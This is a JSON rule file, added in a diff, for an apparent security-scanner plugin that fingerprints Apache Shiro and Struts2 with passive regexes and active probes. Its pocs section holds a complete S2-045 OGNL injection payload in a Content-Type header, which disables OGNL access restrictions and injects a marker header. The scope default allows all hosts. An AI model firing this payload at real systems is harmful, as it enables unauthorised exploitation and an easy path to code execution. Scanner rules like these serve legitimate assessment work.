@@ -1,0 +1,229 @@
+{
+  "_doc": "规则表（声明式）：当前只内置两个目标 —— Apache Shiro 与 Apache Struts2（精简版；新增框架仍只需改本文件，无需改代码）。frameworks=指纹规则（passive 被动识别信号 / active 主动验证规则），pocs=漏洞检测项，javaHints=Java 栈辅助线索（仅用于给 Shiro/Struts2 登记 UNKNOWN 假设，不单独作为识别结论），scope=默认授权策略。from 可选 set-cookie | header | location | body | raw；re 为正则字符串（默认 i 标志）；confidence=0..100，多信号按 1-Π(1-c/100) 聚合。active 规则三种模式：默认 expect（固定路径+正则信号，可带 headers/cookies，requireStatus=[状态码白名单] 限制只在允许状态码上匹配）；mode=diff（三段式差分：基线 → 对照（默认追加无关参数 __fs_ctl={{marker}}，可用 controlQuery 覆盖，control:false 关闭）→ 变异；query 模板用 {{marker}} 占位；diff 各信号置信度 echoMarker/statusChange/redirect/redirectTarget/structureChange/langChange/echoRewrite/minSimilarity，另有 controlCleanBonus=对照未复现时的加成分、weakCap=弱信号无对照佐证时的置信度上限）；mode=echo（可回显参数探测，query 模板用 {{param}}/{{marker}} 占位，如 {\"__checkbox_{{param}}\":\"{{marker}}\"}，maxCandidates 限定候选参数个数，diff.echoRewrite 判定回显值是否被改写）。对称跟随约定：变异响应是 3xx 时基线/对照也必须跟到落地页再比，跳转目标先做规范化（抹掉 ;jsessionid= 等会话参数），两侧目标一致则判定该入口无差异——否则「登录跳转型站点」会因子虚乌有的 status-change 被误判。防误报约定：主动探测匹配前会把「请求路径回显」从正文抹掉；登录表单/控制台类特征请配 requireStatus:[200]。definitive=true 表示该方法的命中是决定性证据（如 rememberMe=deleteMe 回写、无 Action 映射异常页、devMode webconsole），在主结论排序中优先于差分/回显类推断。框架可加 unknownOnJavaHint/unknownHint：仅见 Java 栈线索时登记一条 UNKNOWN 假设（不排除该框架）。预算：scope.maxRequestsPerApp 是应用池，单个框架份额 = min(池剩余, maxRequestsPerRule×3)，框架内每条规则再按 maxRequestsPerRule 切独立子预算。性能约束（v6.5，SDK v2.6）：代理热路径三级背压 —— 一级用宿主原生摘要 res.headerHash + res.bodyHash 做 15s 快键（不读响应头对象/不解压/不跑正则/不查库）；二级把被动信号拆成 body 段（按 bodyHash 全局缓存，命中即不读 res.body、不跑 body 正则）与 headers 段，按规则命中签名复用；三级才落库。scope.json 走 1s TTL 内存缓存（UI 路径直读盘保持即时一致），应用登记走 60s 内存缓存，自动识别任务在途上限 4 个（饱和时 60s 后重试，不排队），自动识别的跨线程/跨池去重用 floatsuite.cache.setIfAbsent 原子认领。",
+  "version": 10,
+  "scope": {
+    "activeEnabled": true,
+    "autoVerify": true,
+    "allowStateChanging": false,
+    "allowedHosts": ["*"],
+    "denyHosts": [],
+    "allowPrivate": true,
+    "maxRequestsPerApp": 24,
+    "maxRequestsPerRule": 6,
+    "rateLimitMs": 150,
+    "verifyCooldownMs": 600000,
+    "blindCooldownMs": 300000,
+    "budgetWindowMs": 3600000
+  },
+  "probeDefaults": {
+    "headers": {
+      "User-Agent": "FloatSuite-FpProbe/6.5",
+      "Accept": "*/*",
+      "Accept-Encoding": "identity",
+      "Cache-Control": "no-cache",
+      "Connection": "close"
+    },
+    "cookies": {},
+    "proxy": "auto",
+    "timeoutMs": 3500,
+    "readIdleTimeoutMs": 1500,
+    "maxResponseBytes": 262144,
+    "followSameOriginRedirects": 2,
+    "maxPaths": 4
+  },
+  "javaHints": [
+    { "from": "set-cookie", "re": "JSESSIONID\\s*=", "label": "JSESSIONID" },
+    {
+      "from": "header",
+      "re": "(?:^|\\r\\n)(?:server|x-powered-by):\\s*(?:Apache-Coyote|Apache Tomcat|Jetty|JBoss|WildFly|GlassFish|Oracle-WebLogic|Undertow|Resin|Sun-Java-System)",
+      "label": "Java 容器 Server 头"
+    },
+    {
+      "from": "body",
+      "re": "org\\.apache\\.(?:struts|catalina|jasper|shiro)|javax\\.servlet\\.|java\\.lang\\.[A-Z]|Whitelabel Error Page",
+      "label": "Java 错误页/堆栈痕迹"
+    }
+  ],
+  "frameworks": [
+    {
+      "id": "shiro",
+      "name": "Apache Shiro",
+      "category": "Java 权限框架",
+      "layer": "framework",
+      "enabled": true,
+      "confirmAt": 85,
+      "suspectAt": 50,
+      "unknownOnJavaHint": true,
+      "unknownHint": "仅见 Java 栈线索，未见 rememberMe 证据（Cookie 名可能被改写或 RememberMe 被禁用）",
+      "passive": [
+        { "id": "shiro-cookie-deleteme", "from": "set-cookie", "re": "rememberMe\\s*=\\s*deleteMe", "label": "Shiro rememberMe=deleteMe", "confidence": 92 },
+        { "id": "shiro-location-deleteme", "from": "location", "re": "rememberMe\\s*=\\s*deleteMe", "label": "跳转地址带 rememberMe=deleteMe", "confidence": 88 },
+        { "id": "shiro-body-deleteme", "from": "body", "re": "rememberMe\\s*=\\s*deleteMe", "label": "响应体出现 rememberMe=deleteMe", "confidence": 82 },
+        { "id": "shiro-error", "from": "body", "re": "UnavailableSecurityManagerException|org\\.apache\\.shiro\\.|Shiro (?:filter|Exception)", "label": "Shiro 错误标识", "confidence": 72 },
+        { "id": "shiro-rememberme-other", "from": "set-cookie", "re": "rememberMe\\s*=\\s*(?!deleteMe)[^;\\s]+", "label": "非 deleteMe 的 rememberMe Cookie（弱线索）", "confidence": 45, "hint": true }
+      ],
+      "active": [
+        {
+          "id": "shiro-rememberme-verify",
+          "kind": "verify",
+          "definitive": true,
+          "paths": ["/"],
+          "cookies": { "rememberMe": "1" },
+          "expect": [
+            { "from": "set-cookie", "re": "rememberMe\\s*=\\s*deleteMe", "label": "Set-Cookie rememberMe=deleteMe" },
+            { "from": "location", "re": "rememberMe\\s*=\\s*deleteMe", "label": "Location 带 rememberMe=deleteMe" },
+            { "from": "raw", "re": "rememberMe\\s*=\\s*deleteMe", "label": "响应出现 rememberMe=deleteMe" }
+          ],
+          "confidence": 92,
+          "note": "携带 rememberMe=1 请求代表入口，Shiro 会回写 rememberMe=deleteMe"
+        }
+      ]
+    },
+    {
+      "id": "struts2",
+      "name": "Apache Struts2",
+      "category": "Java MVC 框架",
+      "layer": "framework",
+      "enabled": true,
+      "confirmAt": 85,
+      "suspectAt": 45,
+      "unknownOnJavaHint": true,
+      "unknownHint": "仅见 Java 栈线索，未见 Struts2 特征证据（.action/.do 后缀可能被改写、错误页可能被吞掉）",
+      "paths": ["/"],
+      "passive": [
+        { "id": "struts2-problem-report", "from": "body", "re": "Struts Problem Report", "label": "Struts Problem Report", "confidence": 92 },
+        { "id": "struts2-no-action", "from": "body", "re": "There is no Action mapped|No result defined for action|Unable to find action|No action found", "label": "Struts2 Action 映射错误", "confidence": 88 },
+        { "id": "struts2-ognl", "from": "body", "re": "org\\.apache\\.struts2\\.|ognl\\.OgnlException|Invalid field value for field|\\bOgnlException\\b", "label": "Struts2/OGNL 错误页", "confidence": 78 },
+        { "id": "struts2-multiselect", "from": "body", "re": "__multiselect_|__checkbox_|__url_", "label": "Struts2 表单隐藏字段", "confidence": 62, "hint": true },
+        { "id": "struts2-taglib", "from": "body", "re": "<s:(?:form|textfield|submit|select|property)\\b|struts\\.token|struts\\.util\\.template", "label": "Struts2 标签/令牌特征", "confidence": 70, "hint": true },
+        { "id": "struts2-action-url", "from": "body", "re": "\\.action[\"'?#\\s]|/[A-Za-z0-9_\\-]+!\\w+\\.action", "label": ".action 后缀 / 感叹号方法调用", "confidence": 45, "hint": true },
+        { "id": "struts2-location", "from": "location", "re": "\\.action(?:\\?|$)", "label": "跳转地址 .action", "confidence": 50, "hint": true },
+        { "id": "struts2-do-url", "from": "body", "re": "[A-Za-z0-9_\\-]\\.do[\"'?#\\s]", "label": ".do 后缀 Action 映射", "confidence": 42, "hint": true },
+        { "id": "struts2-header", "from": "header", "re": "(?:^|\\r\\n)x-powered-by:\\s*Struts", "label": "X-Powered-By: Struts", "confidence": 88 }
+      ],
+      "active": [
+        {
+          "id": "struts2-404-action",
+          "kind": "verify",
+          "definitive": true,
+          "paths": ["/__fs_probe_s2_f4c1.action"],
+          "expect": [
+            { "from": "body", "re": "Struts Problem Report|There is no Action mapped|No result defined for action|Unable to find action|No action found", "label": "Struts2 无 Action 映射异常页" },
+            { "from": "header", "re": "(?:^|\\r\\n)x-powered-by:\\s*Struts", "label": "X-Powered-By: Struts" }
+          ],
+          "confidence": 90,
+          "note": "请求不存在的 .action 路径：Struts2 默认异常页会回显 Action 映射错误（识别 Struts2 最稳的一招）"
+        },
+        {
+          "id": "struts2-404-do",
+          "kind": "verify",
+          "definitive": true,
+          "paths": ["/__fs_probe_s2_f4c1.do"],
+          "expect": [
+            { "from": "body", "re": "Struts Problem Report|There is no Action mapped|No result defined for action|Unable to find action|No action found", "label": "Struts2 无 Action 映射异常页（.do）" }
+          ],
+          "confidence": 86,
+          "note": "部分部署用 .do 后缀映射到 Struts2 Action"
+        },
+        {
+          "id": "struts2-webconsole",
+          "kind": "verify",
+          "definitive": true,
+          "paths": ["/struts/webconsole.html"],
+          "requireStatus": [200],
+          "expect": [
+            { "from": "body", "re": "Struts2?\\s*web\\s*console|OgnlConsole|webconsole\\.ftl|\\.action\\?debug", "label": "Struts2 devMode 控制台" }
+          ],
+          "confidence": 92,
+          "note": "检测 devMode 下的 Struts2 控制台（/struts/webconsole.html）"
+        },
+        {
+          "id": "struts2-actionerrors",
+          "kind": "verify",
+          "mode": "diff",
+          "paths": ["/"],
+          "query": { "actionErrors": "{{marker}}" },
+          "expect": [
+            { "from": "body", "re": "Struts Problem Report|There is no Action mapped|No result defined for action", "label": "Struts2 框架异常页" }
+          ],
+          "diff": {
+            "echoMarker": 84,
+            "statusChange": 78,
+            "redirect": 70,
+            "redirectTarget": 76,
+            "structureChange": 72,
+            "minSimilarity": 0.75,
+            "controlCleanBonus": 15,
+            "weakCap": 62
+          },
+          "control": true,
+          "confidence": 88,
+          "note": "方法一 actionErrors：三段式差分 —— 基线 → 对照（追加无关参数 __fs_ctl=<marker>）→ 变异（actionErrors=<marker>）。只有变异相对基线的变化在对照请求上不复现时才算该参数特有（+15 加成）；弱信号（structureChange 等）无对照佐证时置信度封顶 62（只到疑似）。触发 ParametersInterceptor 校验错误 → hasErrors 走 workflow 的 input 结果"
+        },
+        {
+          "id": "struts2-i18n-locale",
+          "kind": "verify",
+          "mode": "diff",
+          "paths": ["/"],
+          "query": { "request_only_locale": "en_US" },
+          "diff": { "langChange": 62, "structureChange": 58, "minSimilarity": 0.8, "weakCap": 50 },
+          "confidence": 60,
+          "note": "方法二 request_only_locale：I18nInterceptor 的一次性 locale（不写 session，低侵入），仅当前请求切换语言；对比基线可见 <html lang> 或文案结构变化"
+        },
+        {
+          "id": "struts2-checkbox",
+          "kind": "verify",
+          "mode": "echo",
+          "paths": ["/"],
+          "paramCandidates": ["keyword", "q", "search", "query", "name", "key", "wd", "id", "user", "code", "msg", "text", "value"],
+          "maxCandidates": 3,
+          "query": { "__checkbox_{{param}}": "{{marker}}" },
+          "diff": { "echoRewrite": 88 },
+          "confidence": 88,
+          "note": "方法三 CheckboxInterceptor：先确认参数 <param> 能被页面回显，再提交 __checkbox_<param>=<marker>；CheckboxInterceptor 会自动补成 <param>=false，回显值由标记变为 false 即确认"
+        }
+      ]
+    }
+  ],
+  "pocs": [
+    {
+      "id": "struts2-s2-045",
+      "techId": "struts2",
+      "title": "Struts2 S2-045 Content-Type OGNL 注入（响应头回显确认）",
+      "severity": "critical",
+      "kind": "exploit",
+      "enabled": true,
+      "implemented": true,
+      "requiresApproval": true,
+      "method": "GET",
+      "path": "/",
+      "headers": {
+        "Content-Type": "%{(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#resp=@org.apache.struts2.ServletActionContext@getResponse()).(#resp.addHeader('X-Fp-S2-045','struck')).}.multipart/form-data"
+      },
+      "expect": [{ "from": "header", "re": "x-fp-s2-045:\\s*struck", "label": "S2-045 回显头 X-Fp-S2-045: struck" }],
+      "description": "通过恶意 Content-Type 触发 OGNL 表达式执行，仅在响应中注入安全标记头 X-Fp-S2-045 证明可利用，不执行任何系统命令；因请求会进入 OGNL 求值，需显式审批（allowStateChanging）后才允许执行。"
+    },
+    {
+      "id": "shiro-rememberme-550",
+      "techId": "shiro",
+      "title": "Shiro rememberMe 反序列化（Cookie 加密为 AES-CBC，需密钥爆破）",
+      "severity": "critical",
+      "kind": "manual",
+      "enabled": true,
+      "implemented": false,
+      "requiresApproval": true,
+      "description": "Shiro 已确认但 rememberMe 反序列化利用依赖默认密钥爆破与 gadget 链，会产生目标侧反序列化行为，交由人工在 Repeater 中验证（本插件不自动发包）。"
+    },
+    {
+      "id": "struts2-s2-059",
+      "techId": "struts2",
+      "title": "Struts2 S2-059 / S2-061 标签属性二次 OGNL 求值",
+      "severity": "high",
+      "kind": "manual",
+      "enabled": true,
+      "implemented": false,
+      "requiresApproval": true,
+      "description": "S2-059/S2-061 需要目标页面存在可控的标签属性入口，依赖具体页面结构，交由人工验证。"
+    }
+  ]
+}
